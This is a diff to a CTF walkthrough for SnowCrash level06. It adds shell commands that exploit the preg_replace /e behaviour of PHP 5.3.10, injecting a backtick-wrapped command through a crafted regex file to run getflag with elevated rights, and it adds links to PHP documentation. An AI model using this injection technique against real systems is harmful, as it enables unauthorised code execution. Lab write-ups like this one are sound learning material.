@@ -1,5 +1,7 @@
 # Abstract
 
+***
+
 # Steps
 
 level06.txt
@@ -30,7 +32,15 @@ print $r;
 
 as we're running on php version 5.3.10 we can use the preg_replace() exploit
 
-# Resources
+```shell
+level06@SnowCrash:~$ touch /tmp/regex.txt
+level06@SnowCrash:~$ echo [x $z] > /tmp/regex.txt
+level06@SnowCrash:~$ ./level06 /tmp/regex.txt "`/bin/getflag`"
+```
+
+***
+
+# Sources
 https://www.w3schools.com/php/php_regex.asp
 
 https://www.php.net/manual/en/function.file-get-contents.php
@@ -59,6 +69,8 @@ https://www.php.net/manual/en/migration70.new-features.php
 
 https://www.php.net/manual/en/regexp.reference.back-references.php
 
+
+***
 
 
 # Appendix
